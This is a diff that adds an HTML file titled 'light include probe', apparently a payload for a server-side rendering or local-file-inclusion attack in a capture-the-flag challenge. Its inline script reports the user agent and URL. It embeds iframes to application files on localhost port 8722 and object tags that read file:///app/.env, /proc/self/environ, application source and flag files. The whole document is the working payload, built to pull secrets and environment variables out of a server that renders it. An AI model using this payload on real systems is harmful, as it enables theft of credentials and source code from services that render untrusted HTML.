@@ -1,0 +1,59 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<style>
+body { font-family: monospace; font-size: 13px; white-space: pre-wrap; }
+iframe, object { width: 1150px; height: 520px; border: 1px solid #333; display: block; margin: 8px 0 20px; }
+h1,h2,h3 { font-family: sans-serif; }
+</style>
+</head>
+<body>
+<h1>light include probe</h1>
+<script>
+document.write("<pre>JS_RUN=1\nUA=" + navigator.userAgent + "\nURL=" + location.href + "</pre>");
+</script>
+
+<h2>HTTP localhost</h2>
+<h3>http://127.0.0.1:8722/main.js</h3>
+<iframe src="http://127.0.0.1:8722/main.js"></iframe>
+
+<h3>http://127.0.0.1:8722/package.json</h3>
+<iframe src="http://127.0.0.1:8722/package.json"></iframe>
+
+<h3>http://127.0.0.1:8722/index.js</h3>
+<iframe src="http://127.0.0.1:8722/index.js"></iframe>
+
+<h3>http://127.0.0.1:8722/server.js</h3>
+<iframe src="http://127.0.0.1:8722/server.js"></iframe>
+
+<h3>http://127.0.0.1:8722/app.js</h3>
+<iframe src="http://127.0.0.1:8722/app.js"></iframe>
+
+<h2>file direct</h2>
+<h3>file:///app/index.js</h3>
+<object data="file:///app/index.js" type="text/plain"></object>
+
+<h3>file:///app/server.js</h3>
+<object data="file:///app/server.js" type="text/plain"></object>
+
+<h3>file:///app/app.js</h3>
+<object data="file:///app/app.js" type="text/plain"></object>
+
+<h3>file:///app/package.json</h3>
+<object data="file:///app/package.json" type="text/plain"></object>
+
+<h3>file:///app/.env</h3>
+<object data="file:///app/.env" type="text/plain"></object>
+
+<h3>file:///proc/self/environ</h3>
+<object data="file:///proc/self/environ" type="text/plain"></object>
+
+<h3>file:///flag</h3>
+<object data="file:///flag" type="text/plain"></object>
+
+<h3>file:///flag.txt</h3>
+<object data="file:///flag.txt" type="text/plain"></object>
+
+</body>
+</html>
